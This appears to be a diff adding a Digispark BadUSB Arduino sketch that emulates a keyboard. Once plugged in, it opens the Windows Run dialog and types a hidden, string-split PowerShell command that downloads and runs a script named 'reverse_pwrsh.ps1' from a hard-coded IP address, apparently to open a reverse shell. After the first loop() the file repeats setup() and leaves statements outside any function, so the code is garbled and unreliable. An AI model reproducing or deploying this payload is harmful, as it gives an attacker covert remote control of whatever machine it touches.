@@ -1,0 +1,35 @@
+#include <DigiKeyboard.h>
+
+
+void setup() {
+  // put your setup code here, to run once:
+  DigiKeyboard.delay(1000);
+  DigiKeyboard.sendKeyStroke(KEY_R, MOD_GUI_LEFT); // GUI + R
+  DigiKeyboard.delay(200);
+  DigiKeyboard.print("powershell -w hidden \"I""EX (New-Ob""ject Net.We""bClient).Do""wnloadString('http://51.79.249.202/target/reverse_pwrsh.ps1');\"");
+  DigiKeyboard.sendKeyStroke(KEY_ENTER);
+  DigiKeyboard.delay(200);
+  DigiKeyboard.print("exit");
+  DigiKeyboard.sendKeyStroke(KEY_ENTER);
+}
+
+void loop() {
+  // put your main code here, to run repeatedly:
+  // In this case, we don't need anything to loop, so it's empty.
+}
+  DigiKeyboard.sendKeyStroke(KEY_ENTER);
+  DigiKeyboard.delay(200);   DigiKeyboard.sendKeyStroke(KEY_ENTER);
+
+  DigiKeyboard.print("exit");
+  DigiKeyboard.sendKeyStroke(KEY_ENTER);
+void setup() {
+  // put your setup code here, to run once:
+  DigiKeyboard.delay(1000);
+  DigiKeyboard.sendKeyStroke(KEY_R, MOD_GUI_LEFT); // GUI + R  // put your setup code here, to run once:
+  DigiKeyboard.delay(1000);
+  DigiKeyboard.delay(200);
+  DigiKeyboard.sendKeyStroke(KEY_ENTER);    DigiKeyboard.print("exit");
+  DigiKeyboard.delay(200);
+  DigiKeyboard.print("exit");
+  DigiKeyboard.sendKeyStroke(KEY_ENTER);
+}
